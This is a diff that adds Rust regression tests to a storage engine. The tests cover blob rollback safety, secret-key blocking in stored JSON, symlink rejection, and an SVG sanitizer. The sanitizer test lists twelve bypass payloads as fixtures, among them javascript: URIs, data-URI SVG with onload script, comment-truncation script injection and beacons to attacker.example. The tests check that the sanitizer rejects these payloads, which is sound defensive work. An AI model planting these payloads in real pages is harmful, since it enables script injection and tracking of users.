@@ -1328,3 +1328,292 @@ fn w115b_svg_namespace_blob_heal_atomic_backup_and_concurrent_gc() {
         handle.join().expect("join blob concurrency worker");
     }
 }
+
+#[test]
+fn h02_blob_files_survive_commit_rollback_and_reap_only_after_commit() {
+    let ws = TempWorkspace::new("h02-blob-commit-rollback");
+    let engine = StorageEngine::open(ws.paths()).expect("open storage");
+
+    let avatar_v1 = minimal_png_bytes(51);
+    let avatar_v2 = minimal_png_bytes(52);
+    let theme_v1 = minimal_png_bytes(53);
+
+    let meta_avatar = engine
+        .put_blob("avatar-1", BlobPurpose::AssistantAvatar, &avatar_v1, 100)
+        .expect("put avatar v1");
+    let meta_theme = engine
+        .put_blob("theme-1", BlobPurpose::CustomThemeBg, &theme_v1, 101)
+        .expect("put theme v1");
+    let avatar_disk_path = ws.paths().blobs_dir().join(&meta_avatar.rel_path);
+    let theme_disk_path = ws.paths().blobs_dir().join(&meta_theme.rel_path);
+    assert!(avatar_disk_path.is_file());
+    assert!(theme_disk_path.is_file());
+
+    // 通过 DEFERRABLE INITIALLY DEFERRED 外键让 DELETE 语句在事务体内成功、但 tx.commit() 失败回滚，
+    // 精确复现 H-02：旧实现在 tx.commit() 前删文件会导致已提交资产物理文件被永久破坏。
+    {
+        let conn = rusqlite::Connection::open(ws.paths().db_path()).expect("open raw sqlite");
+        conn.execute_batch(
+            "PRAGMA foreign_keys = ON;
+             CREATE TABLE _test_blob_pin (
+                 blob_id TEXT NOT NULL REFERENCES asset_blobs(id) DEFERRABLE INITIALLY DEFERRED
+             );
+             INSERT INTO _test_blob_pin (blob_id) VALUES ('avatar-1'), ('theme-1');",
+        )
+        .expect("create deferred fk pin");
+    }
+
+    assert!(
+        engine
+            .put_blob("avatar-2", BlobPurpose::AssistantAvatar, &avatar_v2, 200)
+            .is_err(),
+        "受延迟外键约束阻断时 put_blob 提交必须失败"
+    );
+    assert!(
+        engine.delete_blob("theme-1").is_err(),
+        "受延迟外键约束阻断时 delete_blob 提交必须失败"
+    );
+    assert!(
+        engine
+            .delete_blobs_by_purpose(BlobPurpose::CustomThemeBg)
+            .is_err(),
+        "受延迟外键约束阻断时 delete_blobs_by_purpose 提交必须失败"
+    );
+
+    // 提交回滚后，原有物理文件与可读字节必须 100% 完好。
+    assert!(avatar_disk_path.is_file());
+    assert!(theme_disk_path.is_file());
+    assert_eq!(
+        engine
+            .read_blob_bytes("avatar-1")
+            .expect("avatar-1 intact")
+            .1,
+        avatar_v1
+    );
+    assert_eq!(
+        engine.read_blob_bytes("theme-1").expect("theme-1 intact").1,
+        theme_v1
+    );
+
+    // 解除延迟外键后，提交成功并回收孤儿物理文件。
+    {
+        let conn = rusqlite::Connection::open(ws.paths().db_path()).expect("open raw sqlite");
+        conn.execute_batch("DROP TABLE _test_blob_pin;")
+            .expect("drop pin");
+    }
+    engine
+        .put_blob("avatar-2", BlobPurpose::AssistantAvatar, &avatar_v2, 300)
+        .expect("put avatar v2 after unpin");
+    assert!(
+        !avatar_disk_path.exists(),
+        "提交成功后旧 avatar 孤儿文件应被回收"
+    );
+    assert!(
+        engine
+            .delete_blob("theme-1")
+            .expect("delete theme-1 after unpin")
+    );
+    assert!(
+        !theme_disk_path.exists(),
+        "提交成功后 theme-1 孤儿文件应被回收"
+    );
+}
+
+#[test]
+fn h03_svg_guard_blocks_smil_data_uri_unclosed_comment_pi_and_external_refs() {
+    let bypass_vectors: [(&str, &[u8]); 12] = [
+        (
+            "smil_set_entity_js",
+            br##"<svg xmlns="http://www.w3.org/2000/svg"><a href="#"><set attributeName="href" to="&#x6a;avascript:alert(1)"/></a></svg>"##,
+        ),
+        (
+            "smil_animate",
+            br#"<svg xmlns="http://www.w3.org/2000/svg"><rect width="10" height="10"><animate attributeName="x" from="0" to="10"/></rect></svg>"#,
+        ),
+        (
+            "href_data_svg",
+            br#"<svg xmlns="http://www.w3.org/2000/svg"><a href="data:image/svg+xml;base64,PHN2ZyBvbmxvYWQ9YWxlcnQoMSk+PC9zdmc+"><rect width="32" height="32"/></a></svg>"#,
+        ),
+        (
+            "href_data_xhtml",
+            br#"<svg xmlns="http://www.w3.org/2000/svg"><a xlink:href="data:application/xhtml+xml,<html/>"><rect width="8" height="8"/></a></svg>"#,
+        ),
+        (
+            "use_data_svg",
+            br#"<svg xmlns="http://www.w3.org/2000/svg"><use href="data:image/svg+xml;base64,PHN2Zy8+#x"/></svg>"#,
+        ),
+        (
+            "unclosed_comment_truncation",
+            br#"<svg xmlns="http://www.w3.org/2000/svg"><!--><script>alert(1)</script></svg>"#,
+        ),
+        (
+            "xml_stylesheet_pi",
+            br#"<?xml-stylesheet type="text/xsl" href="https://attacker.example/evil.xsl"?><svg xmlns="http://www.w3.org/2000/svg"/>"#,
+        ),
+        (
+            "unclosed_pi",
+            br#"<svg xmlns="http://www.w3.org/2000/svg"><?xml version="1.0""#,
+        ),
+        (
+            "image_external_beacon",
+            br#"<svg xmlns="http://www.w3.org/2000/svg"><image href="https://attacker.example/beacon"/></svg>"#,
+        ),
+        (
+            "style_import",
+            br#"<svg xmlns="http://www.w3.org/2000/svg"><style>@import url(https://attacker.example/x.css);</style></svg>"#,
+        ),
+        (
+            "doctype_declaration",
+            br#"<!DOCTYPE svg PUBLIC "-//W3C//DTD SVG 1.1//EN" "http://www.w3.org/Graphics/SVG/1.1/DTD/svg11.dtd"><svg xmlns="http://www.w3.org/2000/svg"/>"#,
+        ),
+        (
+            "inline_style_external_url",
+            br#"<svg xmlns="http://www.w3.org/2000/svg"><rect style="fill: url(https://attacker.example/p.svg)" width="10" height="10"/></svg>"#,
+        ),
+    ];
+
+    for (name, payload) in bypass_vectors {
+        let err = mm3a_storage::blobs::sniff_and_validate_asset(payload)
+            .expect_err(&format!("SVG bypass vector `{name}` must be rejected"));
+        assert_eq!(
+            err.code(),
+            StorageErrorCode::StorageInvalidMime,
+            "vector `{name}` expected StorageInvalidMime, got {err:?}"
+        );
+    }
+
+    // 正向控制：标准静态矢量（含前置 <?xml?>、完整注释、本地梯度 url(#grad) 与本地片段 href="#sec"）必须放行。
+    let safe_static_svg = br##"<?xml version="1.0" encoding="UTF-8"?>
+<!-- safe static vector -->
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 32 32">
+  <defs>
+    <linearGradient id="g1"><stop offset="0%" stop-color="#38bdf8"/></linearGradient>
+  </defs>
+  <a href="#g1"><circle cx="16" cy="16" r="14" fill="url(#g1)"/></a>
+</svg>"##;
+    let sniffed = mm3a_storage::blobs::sniff_and_validate_asset(safe_static_svg)
+        .expect("safe static svg must pass");
+    assert_eq!(sniffed.mime_type, "image/svg+xml");
+}
+
+#[test]
+fn m04_sensitive_json_arrays_objects_blocked_on_write_and_sanitized_on_export() {
+    let ws = TempWorkspace::new("m04-sensitive-json");
+    let engine = StorageEngine::open(ws.paths()).expect("open storage");
+
+    engine
+        .upsert_ai_conversation(&AiConversation {
+            id: "conv-m04".to_owned(),
+            scene: AiScene::Diagnostics,
+            title: "Acoustic review".to_owned(),
+            provider_id: "offline".to_owned(),
+            model_id: "rule".to_owned(),
+            pinned: false,
+            created_at: 100,
+            updated_at: 100,
+        })
+        .expect("upsert conv");
+
+    for (idx, payload) in [
+        json!({ "Authorization": ["Basic dXNlcjpwYXNz"] }),
+        json!({ "apiKey": { "raw": "custom-provider-key-xyz" } }),
+        json!({ "nested": { "token": [123_456] } }),
+    ]
+    .into_iter()
+    .enumerate()
+    {
+        let err = engine
+            .append_ai_message(&AiMessage {
+                id: format!("msg-leak-{idx}"),
+                conversation_id: "conv-m04".to_owned(),
+                role: AiMessageRole::Assistant,
+                content: "normal acoustics".to_owned(),
+                source: AiMessageSource::RemoteLlm,
+                structured_json: Some(payload),
+                created_at: 110 + i64::try_from(idx).unwrap_or(0),
+            })
+            .expect_err("non-string payload under sensitive key must be blocked");
+        assert_eq!(err.code(), StorageErrorCode::StorageSecretLeakBlocked);
+    }
+
+    // 模拟历史库中残留未拦截的敏感数组消息与含空 sensitive 键的普通消息，验证导出过滤 + 纵深清洗。
+    {
+        let conn = rusqlite::Connection::open(ws.paths().db_path()).expect("open raw sqlite");
+        conn.execute(
+            "INSERT INTO ai_messages (id, conversation_id, role, content, structured_json, created_at) \
+             VALUES (?1, 'conv-m04', 'assistant', 'legacy leak', ?2, 200)",
+            rusqlite::params![
+                "msg-legacy-leak",
+                r#"{"Authorization":["Basic dXNlcjpwYXNz"]}"#
+            ],
+        )
+        .expect("insert legacy leak row");
+        conn.execute(
+            "INSERT INTO ai_messages (id, conversation_id, role, content, structured_json, created_at) \
+             VALUES (?1, 'conv-m04', 'assistant', 'benign note', ?2, 201)",
+            rusqlite::params!["msg-benign", r#"{"summary":"ok","apiKey":null}"#],
+        )
+        .expect("insert benign row");
+    }
+
+    let bundle = engine
+        .export_bundle("0.3.0", "2026-01-01T00:00:00Z", None)
+        .expect("export bundle");
+    let conv = bundle
+        .ai_conversations
+        .iter()
+        .find(|c| c.conversation.id == "conv-m04")
+        .expect("find conv");
+    assert_eq!(conv.messages.len(), 1);
+    assert_eq!(conv.messages[0].id, "msg-benign");
+    let exported_json = conv.messages[0]
+        .structured_json
+        .as_ref()
+        .expect("structured json present");
+    assert_eq!(exported_json.get("summary"), Some(&json!("ok")));
+    assert!(
+        exported_json.get("apiKey").is_none(),
+        "export 纵深清洗必须剔除敏感键名"
+    );
+}
+
+#[cfg(unix)]
+#[test]
+fn l02_blob_backend_rejects_symlinks_on_read_and_write() {
+    use std::os::unix::fs::symlink;
+
+    let ws = TempWorkspace::new("l02-blob-symlink");
+    let engine = StorageEngine::open(ws.paths()).expect("open storage");
+
+    let target_file = ws.root().join("outside-secret.txt");
+    fs::write(&target_file, b"outside-secret").expect("write outside target");
+
+    // 1. 读路径：将已提交资产物理文件替换为符号链接，read_blob_bytes 必须返回 UnsafePath。
+    let png_a = minimal_png_bytes(61);
+    let meta_a = engine
+        .put_blob("sym-read", BlobPurpose::CustomThemeBg, &png_a, 100)
+        .expect("put valid blob");
+    let disk_a = ws.paths().blobs_dir().join(&meta_a.rel_path);
+    fs::remove_file(&disk_a).expect("remove real blob");
+    symlink(&target_file, &disk_a).expect("plant read symlink");
+
+    let read_err = engine
+        .read_blob_bytes("sym-read")
+        .expect_err("symlink blob must be rejected on read");
+    assert_eq!(read_err.code(), StorageErrorCode::StoragePathUnsafe);
+
+    // 2. 写路径：预先在目标 rel_path 放置符号链接，put_blob 必须拒绝而非跟随覆盖。
+    let png_b = minimal_png_bytes(62);
+    let sha_b = compute_sha256_hex(&png_b);
+    let disk_b = ws.paths().blobs_dir().join(format!("{sha_b}.png"));
+    symlink(&target_file, &disk_b).expect("plant write symlink");
+
+    let write_err = engine
+        .put_blob("sym-write", BlobPurpose::CustomThemeBg, &png_b, 101)
+        .expect_err("symlink blob target must be rejected on write");
+    assert_eq!(write_err.code(), StorageErrorCode::StoragePathUnsafe);
+    assert_eq!(
+        fs::read(&target_file).expect("outside target untouched"),
+        b"outside-secret"
+    );
+}
